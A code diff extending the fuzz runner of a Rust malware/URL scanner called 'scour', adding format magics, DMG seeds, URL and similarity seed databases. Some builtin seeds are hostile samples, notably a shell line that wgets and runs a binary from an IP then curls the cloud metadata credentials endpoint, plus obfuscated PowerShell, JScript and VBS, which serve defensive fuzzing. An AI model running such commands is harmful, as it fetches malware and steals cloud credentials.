@@ -4,8 +4,10 @@
 //!   cargo run --release --bin fuzz_runner -- [--secs 30] [--threads 4] [--crash-dir /tmp/crashes] [CORPUS_DIR...]
 //!
 //! Exercises all format parsers (`fuzz_all_parsers`), the full recursive scanner
-//! (`fuzz_scanner`), signature/YARA parsers (`fuzz_sig_parsers`), and `.scdb` loader
-//! under `catch_unwind`, recording any panic inputs or slow (>250ms) DoS inputs.
+//! (`fuzz_scanner`, with URL checks `fuzz_scanner_urls`, with similarity checks
+//! `fuzz_scanner_sim`), signature/YARA parsers
+//! (`fuzz_sig_parsers`), and `.scdb` loader under `catch_unwind`, recording any panic inputs
+//! or slow (>250ms) DoS inputs.
 
 use scour::db::Db;
 use scour::fuzzing;
@@ -44,6 +46,8 @@ const MAGICS: &[&[u8]] = &[
     b"\xFD7zXZ\x00",
     b"\x28\xB5\x2F\xFD",
     b"MSCF\x00\x00\x00\x00",
+    b"\x16\x00-lh5-",
+    b"ITSF\x03\x00\x00\x00\x60\x00\x00\x00",
     b"070701",
     b"070707",
     b"\xC7\x71",
@@ -63,6 +67,12 @@ const MAGICS: &[&[u8]] = &[
     b"<svg onload=alert(1)><script>",
     b"From: a@b\r\nContent-Type: multipart/mixed; boundary=X\r\n\r\n--X\r\nContent-Transfer-Encoding: base64\r\n\r\n",
     b"SCDB\x07\x00\x00\x00",
+    b"!<arch>\n",
+    b"\xED\xAB\xEE\xDB\x03\x00",
+    b"\x04\x22\x4D\x18\x60\x40\x82",
+    b"#@~^AAAAAA==\x23",
+    b"SCURL\x01\x00\x00",
+    b"SCSIM\x01\x00\x00",
 ];
 
 const INTERESTING_U8: &[u8] = &[0x00, 0x01, 0x07, 0x08, 0x09, 0x0A, 0x0D, 0x1F, 0x20, 0x22, 0x28, 0x29, 0x3B, 0x5C, 0x7F, 0x80, 0x90, 0xFE, 0xFF];
@@ -75,9 +85,154 @@ fn builtin_seeds() -> Vec<Vec<u8>> {
     seeds.push(b"<a href=\"data:application/octet-stream;base64,TVqQAA==\">x</a>".to_vec());
     seeds.push(b"<?php eval(gzinflate(base64_decode('eJzLSM3JyQcABJgB8g=='))); ?>".to_vec());
     seeds.push(b"powershell -enc SQBFAFgA".to_vec());
+    seeds.push(b"<a href=\"&#104;ttps:\\\\evil.example.com/x?a=1&amp;b=2\">x</a> www.evil.example.com/p <meta http-equiv=refresh content=\"0;url=//evil.example.com\">".to_vec());
+    seeds.push(b"h\0t\0t\0p\0s\0:\0/\0/\0e\0v\0i\0l\0.\0e\0x\0a\0m\0p\0l\0e\0.\0c\0o\0m\0/\0".to_vec());
+    seeds.push(b"{\\rtf1{\\field{\\*\\fldinst HYPERLINK \"ht{}tp://ev\\'69l.example.com/\\u120?\"}}}".to_vec());
+    seeds.push(b"%PDF-1.4\n1 0 obj<</A<</S/URI/URI(http\\072//evil.example.com/a)>>/B<</URI<68747470733a2f2f6576696c2e6578616d706c652e636f6d2f>>>>endobj".to_vec());
+    seeds.push(b"[InternetShortcut]\r\nURL=https://nam02.safelinks.protection.outlook.com/?url=https%3A%2F%2Fevil.example.com%2F\r\n".to_vec());
     seeds.push(b"POST /scan?policy=strict&allmatch=1 HTTP/1.1\r\nHost: localhost\r\nAuthorization: Bearer fuzz-secret-key\r\nContent-Type: multipart/form-data; boundary=BOUND\r\nContent-Length: 96\r\n\r\n--BOUND\r\nContent-Disposition: form-data; name=\"file\"; filename=\"a.png\"\r\nContent-Type: image/png\r\n\r\nhi\r\n--BOUND--\r\n".to_vec());
     seeds.push(b"POST /scan HTTP/1.1\r\nHost: localhost\r\nTransfer-Encoding: chunked\r\n\r\n5\r\nhello\r\n0\r\n\r\n".to_vec());
+    // URL feeds: CSV exports with quoting, a list with a provider entry count, a download state file.
+    seeds.push(b"# \"first_seen_utc\",\"ioc_id\",\"ioc_value\",\"ioc_type\"\n\"2026-01-01\", \"1\", \"http://a.example.net/x\"\"y\", \"url\"\n\"2026-01-01\", \"2\", \"[2001:db8::1]:443\", \"ip:port\"\nphish_id,url,verified,online\n1,\"https://b.example.org/a,b\",yes,no\n# id,dateadded,url,url_status\n\"1\",\"x\",\"http://c.example.com/\",\"offline\"\n".to_vec());
+    seeds.push(b"# Title: HaGeZi Feodo Tracker\r\n# Number of entries: 2\r\n*.bad.example.com\r\n0.0.0.0 evil.example.org\r\n198.51.100.1/32\r\n# END 2 entries\r\n// ===END PRIVATE DOMAINS===\nchecked\t1\netag\t\"x\"\npending\tab\n".to_vec());
+    // New parsers & heuristics: YARA modules, PS1/JS/VBS deobfuscators, UPX ELF, Unix/cloud scripts, similarity lists
+    seeds.push(b"import \"pe\"\nimport \"elf\"\nimport \"dotnet\"\nrule mod_test { strings: $a = \"aa\" $b = \"bb\" condition: (#a + #b) == 1 and (pe.imphash() == \"0123456789abcdef0123456789abcdef\" or elf.type == elf.ET_EXEC or dotnet.is_dotnet) }".to_vec());
+    seeds.push(b"$p = \"H4sIAAAAAAAA/0tMSk5JLEoFAA==\"; [IO.Compression.GzipStream]::new([IO.MemoryStream][Convert]::FromBase64String($p), 0); I`n`v`o`k`e-E`x`p`r`e`s`s`i`o`n ($x -bxor 0x42)".to_vec());
+    seeds.push(br#"var o = new ActiveXObject("W"+"S"+"c"+"r"+"i"+"p"+"t"+"."+"S"+"h"+"e"+"l"+"l"); eval(String.fromCharCode(87,83,99,114,105,112,116,46,83,104,101,108,108)); var h = "\x57\x53\x63\x72\x69\x70\x74\x2e\x53\x68\x65\x6c\x6c\x2e\x52\x75\x6e";"#.to_vec());
+    seeds.push(b"Dim x : x = Chr(80+7)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116) : ExecuteGlobal StrReverse(x)".to_vec());
+    seeds.push(b"#!/bin/sh\ncd /tmp; wget http://45.33.12.9/m -O a && chmod +x a && ./a; curl http://169.254.169.254/latest/meta-data/iam/security-credentials/".to_vec());
+    seeds.push(b"\"2026-01-01\",\"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\",\"d41d8cd98f00b204e9800998ecf8427e\",\"da39a3ee5e6b4b0d3255bfef95601890afd80709\",\"r\",\"a.exe\",\"exe\",\"app\",\"TestSig\",\"n/a\",\"0\",\"0123456789abcdef0123456789abcdef\",\"3:abc:def\",\"T10D446C82BB86ADE7C604063689BF43193338F6D11B869B131D79B2351E176F0BD8B617\"\n".to_vec());
+    seeds.extend(dmg_seeds());
     seeds
+}
+
+/// A small HFS+ volume (one file, one resource fork, a `decmpfs` attribute) on its own and in a
+/// UDIF disk image with raw, zero, zlib and ADC chunks, so that mutations reach `dmg` and `hfs`.
+fn dmg_seeds() -> Vec<Vec<u8>> {
+    use std::io::Write;
+    let be16 = |v: &mut Vec<u8>, o: usize, x: u16| v[o..o + 2].copy_from_slice(&x.to_be_bytes());
+    let be32 = |v: &mut Vec<u8>, o: usize, x: u32| v[o..o + 4].copy_from_slice(&x.to_be_bytes());
+    let be64 = |v: &mut Vec<u8>, o: usize, x: u64| v[o..o + 8].copy_from_slice(&x.to_be_bytes());
+    // 512-byte blocks: 2 volume header, 4-5 catalog (header node, leaf), 6-7 attributes, 8 data, 9 resource fork
+    let mut vol = vec![0u8; 10 * 512];
+    vol[1024..1028].copy_from_slice(b"H+\0\x04");
+    be32(&mut vol, 1024 + 40, 512);
+    be32(&mut vol, 1024 + 44, 10);
+    for (fork, size, start, count) in [(272, 1024u64, 4u32, 2u32), (352, 1024, 6, 2)] {
+        be64(&mut vol, 1024 + fork, size);
+        be32(&mut vol, 1024 + fork + 12, count);
+        be32(&mut vol, 1024 + fork + 16, start);
+        be32(&mut vol, 1024 + fork + 20, count);
+    }
+    for base in [4 * 512, 6 * 512] {
+        vol[base + 8] = 1; // header node
+        be16(&mut vol, base + 10, 3);
+        be16(&mut vol, base + 14, 1); // depth
+        be32(&mut vol, base + 16, 1); // root
+        be32(&mut vol, base + 20, 1); // leaf records
+        be32(&mut vol, base + 24, 1); // first leaf
+        be32(&mut vol, base + 28, 1); // last leaf
+        be16(&mut vol, base + 32, 512); // node size
+        be32(&mut vol, base + 36, 2); // total nodes
+        be16(&mut vol, base + 510, 14);
+    }
+    // catalog leaf: key (parent 2, name "a") and a file record (CNID 16, mode 0100644, data and resource forks)
+    let leaf = 5 * 512;
+    vol[leaf + 8] = 0xFF;
+    vol[leaf + 9] = 1;
+    be16(&mut vol, leaf + 10, 1);
+    be16(&mut vol, leaf + 14, 8);
+    be32(&mut vol, leaf + 16, 2);
+    be16(&mut vol, leaf + 20, 1);
+    be16(&mut vol, leaf + 22, u16::from(b'a'));
+    let rec = leaf + 24;
+    be16(&mut vol, rec, 2);
+    be32(&mut vol, rec + 8, 16);
+    be16(&mut vol, rec + 42, 0o100644);
+    for (fork, block, len) in [(88, 8u32, 5u64), (168, 9, 7)] {
+        be64(&mut vol, rec + fork, len);
+        be32(&mut vol, rec + fork + 12, 1);
+        be32(&mut vol, rec + fork + 16, block);
+        be32(&mut vol, rec + fork + 20, 1);
+    }
+    be16(&mut vol, leaf + 510, 14);
+    be16(&mut vol, leaf + 508, (rec + 248 - leaf) as u16);
+    // attributes leaf: com.apple.decmpfs of CNID 17, type 3 (zlib)
+    let al = 7 * 512;
+    vol[al + 8] = 0xFF;
+    vol[al + 9] = 1;
+    be16(&mut vol, al + 10, 1);
+    let name: Vec<u8> = "com.apple.decmpfs".encode_utf16().flat_map(|c| c.to_be_bytes()).collect();
+    be16(&mut vol, al + 14, (12 + name.len()) as u16);
+    be32(&mut vol, al + 18, 17);
+    be16(&mut vol, al + 26, (name.len() / 2) as u16);
+    vol[al + 28..al + 28 + name.len()].copy_from_slice(&name);
+    let r = al + 28 + name.len();
+    let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::default());
+    let _ = z.write_all(b"compressed file content");
+    let mut attr = b"fpmc\x03\0\0\0\x17\0\0\0\0\0\0\0".to_vec();
+    attr.extend(z.finish().unwrap_or_default());
+    be32(&mut vol, r, 0x10);
+    be32(&mut vol, r + 12, attr.len() as u32);
+    vol[r + 16..r + 16 + attr.len()].copy_from_slice(&attr);
+    be16(&mut vol, al + 510, 14);
+    be16(&mut vol, al + 508, (r + 16 + attr.len() - al) as u16);
+    vol[8 * 512..8 * 512 + 5].copy_from_slice(b"hello");
+    vol[9 * 512..9 * 512 + 7].copy_from_slice(b"rsrcfrk");
+
+    // UDIF: partition 0 = the volume (raw chunk, zlib chunk, zero chunk), partition 1 = ADC literals
+    let mut img = Vec::new();
+    let mut tables = Vec::new();
+    let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::default());
+    let _ = z.write_all(&vol[2048..]);
+    let zl = z.finish().unwrap_or_default();
+    let adc: Vec<u8> = [&[0x84u8][..], b"hello"].concat();
+    let parts: [Vec<(u32, u64, Vec<u8>)>; 2] = [vec![(1, 4, vol[..2048].to_vec()), (0x8000_0005, 6, zl), (0, 2, Vec::new())], vec![(0x8000_0004, 1, adc)]];
+    for chunks in parts {
+        let mut m = vec![0u8; 204];
+        m[..4].copy_from_slice(b"mish");
+        be32(&mut m, 4, 1);
+        let mut sector = 0u64;
+        for (kind, sectors, bytes) in &chunks {
+            let mut c = vec![0u8; 40];
+            be32(&mut c, 0, *kind);
+            be64(&mut c, 8, sector);
+            be64(&mut c, 16, *sectors);
+            be64(&mut c, 24, img.len() as u64);
+            be64(&mut c, 32, bytes.len() as u64);
+            img.extend_from_slice(bytes);
+            m.extend(c);
+            sector += sectors;
+        }
+        let mut end = vec![0u8; 40];
+        be32(&mut end, 0, 0xFFFF_FFFF);
+        be64(&mut end, 8, sector);
+        m.extend(end);
+        be64(&mut m, 16, sector);
+        be32(&mut m, 200, chunks.len() as u32 + 1);
+        tables.push(m);
+    }
+    const B64: &[u8] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    let b64 = |d: &[u8]| -> String {
+        d.chunks(3)
+            .flat_map(|c| {
+                let n = (u32::from(c[0]) << 16) | (u32::from(*c.get(1).unwrap_or(&0)) << 8) | u32::from(*c.get(2).unwrap_or(&0));
+                (0..4).map(move |i| if i <= c.len() { B64[(n >> (18 - 6 * i) & 63) as usize] as char } else { '=' })
+            })
+            .collect()
+    };
+    let dicts: String = tables.iter().map(|m| format!("<dict><key>Data</key><data>{}</data><key>Name</key><string>p</string></dict>", b64(m))).collect();
+    let xml = format!("<plist version=\"1.0\"><dict><key>resource-fork</key><dict><key>blkx</key><array>{dicts}</array></dict></dict></plist>\n");
+    let xml_off = img.len() as u64;
+    img.extend_from_slice(xml.as_bytes());
+    let mut koly = vec![0u8; 512];
+    koly[..4].copy_from_slice(b"koly");
+    be32(&mut koly, 4, 4);
+    be32(&mut koly, 8, 512);
+    be64(&mut koly, 216, xml_off);
+    be64(&mut koly, 224, xml.len() as u64);
+    img.extend(koly);
+    vec![vol, img]
 }
 
 fn load_corpus(dirs: &[PathBuf]) -> Vec<Vec<u8>> {
@@ -91,12 +246,12 @@ fn load_corpus(dirs: &[PathBuf]) -> Vec<Vec<u8>> {
                     stack.push(e.path());
                 }
             }
-        } else if md.is_file() && md.len() <= (256 << 10) {
-            if let Ok(b) = std::fs::read(&p) {
-                if !b.is_empty() {
-                    seeds.push(b);
-                }
-            }
+        } else if md.is_file()
+            && md.len() <= (256 << 10)
+            && let Ok(b) = std::fs::read(&p)
+            && !b.is_empty()
+        {
+            seeds.push(b);
         }
     }
     seeds
@@ -211,8 +366,53 @@ fn build_seed_db(dir: &Path) -> Arc<Db> {
     )
     .unwrap();
     let out = dir.join("seed.scdb");
-    scour::compile::compile(&[ndb, ldb, cdb, yar], &out).expect("compile seed db");
-    Arc::new(Db::open(&out).expect("open seed db"))
+    let inputs = [ndb, ldb, cdb, yar];
+    scour::compile::compile(&inputs, &out).expect("compile seed db");
+    let delta = dir.join("seed.delta");
+    scour::compile::compile_delta(&inputs, &inputs, &delta, Default::default()).expect("compile seed delta");
+    let db = Db::open(&out).expect("open seed db");
+    Db::open_delta(&delta, &db, &db).expect("open seed delta");
+    Arc::new(db)
+}
+
+fn build_seed_sim_db(dir: &Path) -> scour::sim::db::SimDb {
+    use scour::sim::build::{compile, CompileOptions, FeedSpec};
+    let imp = dir.join("seed-imphash.txt");
+    let tlsh = dir.join("seed-tlsh.txt");
+    let ssdeep = dir.join("seed-ssdeep.txt");
+    std::fs::write(&imp, "1fdd9ff9d5178e288e8ef61b983d3dc7:1031 seed-pe\n").unwrap();
+    std::fs::write(&tlsh, "T10D446C82BB86ADE7C604063689BF43193338F6D11B869B131D79B2351E176F0BD8B617 seed-pe\nT18FD33C617D7A0419E8252F8ED17124735E1B7E80961FA4EE2843A3CDB8789FF90BDE05 seed-text\n").unwrap();
+    std::fs::write(&ssdeep, "6144:hB0+j1qmbjhZenzhahbiqTcCQCzfpSMoEaNAv3:YUokIzS/cC3zfpSCa+3 seed-pe\n768:uFBm3zCX+ThWKslZGF2FmkiG07OMagosreY3Q9CNrLbj8qtbQkelDZpBWYknNMqx:YYDsiF85H+aDOQMrvFxuUHEq seed-text\n").unwrap();
+    let spec = |name: &str, format: &str, p: &Path| FeedSpec::parse(&format!("{name}:{format}:{}", p.display())).unwrap();
+    let opts = CompileOptions { feeds: vec![spec("seed-imp", "imphash", &imp), spec("seed-tlsh", "tlsh", &tlsh), spec("seed-ssdeep", "ssdeep", &ssdeep)], exclude_files: Vec::new(), default_exclude: true };
+    let out = dir.join("seed.scsim");
+    compile(&opts, &out).expect("compile seed similarity db");
+    scour::sim::db::SimDb::open(&out).expect("open seed similarity db")
+}
+
+fn build_seed_url_db(dir: &Path) -> scour::url::db::UrlDb {
+    use scour::url::build::{compile, CompileOptions, FeedSpec};
+    let domains = dir.join("seed-domains.txt");
+    let urls = dir.join("seed-urls.txt");
+    let ips = dir.join("seed-ips.txt");
+    std::fs::write(&domains, "evil.example.com\nphish.example.net\n").unwrap();
+    std::fs::write(&urls, "http://host.example.org/bad/path\n").unwrap();
+    std::fs::write(&ips, "192.0.2.10\n").unwrap();
+    let spec = |name: &str, format: &str, p: &Path| FeedSpec::parse(&format!("{name}:{format}:{}", p.display())).unwrap();
+    let opts = CompileOptions {
+        feeds: vec![spec("seed-domains", "domains", &domains), spec("seed-urls", "urls", &urls), spec("seed-ips", "ips", &ips)],
+        allow_files: Vec::new(),
+        default_allow: true,
+        redirector_files: Vec::new(),
+        default_redirectors: true,
+        psl_file: None,
+        popular_file: None,
+        popular_top: 0,
+        stale_days: 0,
+    };
+    let out = dir.join("seed.scurl");
+    compile(&opts, &out).expect("compile seed URL db");
+    scour::url::db::UrlDb::open(&out).expect("open seed URL db")
 }
 
 fn main() {
@@ -231,8 +431,17 @@ fn main() {
         }
     }
     let _ = std::fs::create_dir_all(&crash_dir);
-    let seeds = Arc::new(load_corpus(&corpus_dirs));
+    let mut seeds = load_corpus(&corpus_dirs);
     let db = build_seed_db(&crash_dir);
+    // the seed database and a delta database to it (from the same inputs) for the loaders
+    for f in ["seed.scdb", "seed.delta"] {
+        if let Ok(b) = std::fs::read(crash_dir.join(f)) {
+            seeds.push(b);
+        }
+    }
+    let seeds = Arc::new(seeds);
+    let url_db = Arc::new(build_seed_url_db(&crash_dir));
+    let sim_db = Arc::new(build_seed_sim_db(&crash_dir));
 
     eprintln!(
         "scour fuzz_runner: {} seeds, {} threads, {}s duration (crash dir: {})",
@@ -242,16 +451,21 @@ fn main() {
         crash_dir.display()
     );
 
+    const MAX_SAVED_CRASHES: u64 = 200;
+    const MAX_SAVED_SLOW: u64 = 100;
+    let started = Instant::now();
     let iters = Arc::new(AtomicU64::new(0));
     let crashes = Arc::new(AtomicU64::new(0));
     let slow_count = Arc::new(AtomicU64::new(0));
     let slowest: Arc<Mutex<(Duration, usize)>> = Arc::new(Mutex::new((Duration::ZERO, 0)));
-    let deadline = Instant::now() + Duration::from_secs(secs);
+    let deadline = started + Duration::from_secs(secs);
 
     std::thread::scope(|scope| {
         for tid in 0..threads {
             let seeds = seeds.clone();
             let db = db.clone();
+            let url_db = url_db.clone();
+            let sim_db = sim_db.clone();
             let iters = iters.clone();
             let crashes = crashes.clone();
             let slow_count = slow_count.clone();
@@ -261,17 +475,23 @@ fn main() {
                 let mut rng = Rng(0x9E37_79B9_7F4A_7C15u64 ^ (tid as u64 + 1).wrapping_mul(0xBF58_476D_1CE4_E5B9));
                 let mut buf = Vec::with_capacity(8192);
                 let scdb_tmp = crash_dir.join(format!("fuzz-db-{tid}.scdb"));
+                let mut next_heartbeat = started + Duration::from_secs(300);
                 while Instant::now() < deadline {
                     mutate(&mut rng, &seeds, &mut buf);
                     let t0 = Instant::now();
                     let res = std::panic::catch_unwind(std::panic::AssertUnwindSafe(|| {
                         fuzzing::fuzz_all_parsers(&buf);
                         fuzzing::fuzz_scanner(&db, &buf);
+                        fuzzing::fuzz_scanner_urls(&db, &url_db, &buf);
+                        fuzzing::fuzz_scanner_sim(&db, &sim_db, &buf);
                         fuzzing::fuzz_sig_parsers(&buf);
+                        fuzzing::fuzz_agent_and_db(&buf);
                         fuzzing::fuzz_http(&buf);
                         if buf.starts_with(b"SCDB") {
                             let _ = std::fs::write(&scdb_tmp, &buf);
                             let _ = Db::open(&scdb_tmp);
+                            let _ = Db::open_delta(&scdb_tmp, &db, &db);
+                            let _ = Db::validate_delta_bytes(&buf);
                         }
                     }));
                     let dt = t0.elapsed();
@@ -283,19 +503,40 @@ fn main() {
                             .copied()
                             .or_else(|| payload.downcast_ref::<String>().map(|s| s.as_str()))
                             .unwrap_or("(non-string panic)");
-                        let cp = crash_dir.join(format!("crash-{c}-t{tid}.bin"));
-                        let _ = std::fs::write(&cp, &buf);
-                        eprintln!("PANIC #{c} (len={}, iter={n}): {msg} -> saved {}", buf.len(), cp.display());
+                        if c <= MAX_SAVED_CRASHES {
+                            let cp = crash_dir.join(format!("crash-{c}-t{tid}.bin"));
+                            let _ = std::fs::write(&cp, &buf);
+                            eprintln!("PANIC #{c} (len={}, iter={n}): {msg} -> saved {}", buf.len(), cp.display());
+                        }
                     }
                     if dt > Duration::from_millis(250) {
                         let s = slow_count.fetch_add(1, Ordering::Relaxed) + 1;
-                        let sp = crash_dir.join(format!("slow-{s}-{}ms-t{tid}.bin", dt.as_millis()));
-                        let _ = std::fs::write(&sp, &buf);
-                        eprintln!("SLOW #{s} ({:.1}ms, len={}): saved {}", dt.as_secs_f64() * 1000.0, buf.len(), sp.display());
+                        if s <= MAX_SAVED_SLOW {
+                            let sp = crash_dir.join(format!("slow-{s}-{}ms-t{tid}.bin", dt.as_millis()));
+                            let _ = std::fs::write(&sp, &buf);
+                            eprintln!("SLOW #{s} ({:.1}ms, len={}): saved {}", dt.as_secs_f64() * 1000.0, buf.len(), sp.display());
+                        }
                     }
                     let mut sl = slowest.lock().unwrap();
                     if dt > sl.0 {
                         *sl = (dt, buf.len());
+                    }
+                    drop(sl);
+                    if tid == 0 && Instant::now() >= next_heartbeat {
+                        let el = started.elapsed().as_secs_f64().max(0.001);
+                        let (max_dt, max_len) = *slowest.lock().unwrap();
+                        eprintln!(
+                            "[fuzz +{:.0}m] iters={} ({:.0} exec/s), crashes={}, slow={}, slowest={:.1}ms (len={}), {}",
+                            el / 60.0,
+                            iters.load(Ordering::Relaxed),
+                            iters.load(Ordering::Relaxed) as f64 / el,
+                            crashes.load(Ordering::Relaxed),
+                            slow_count.load(Ordering::Relaxed),
+                            max_dt.as_secs_f64() * 1000.0,
+                            max_len,
+                            scour::memstats()
+                        );
+                        next_heartbeat = Instant::now() + Duration::from_secs(300);
                     }
                 }
                 let _ = std::fs::remove_file(&scdb_tmp);
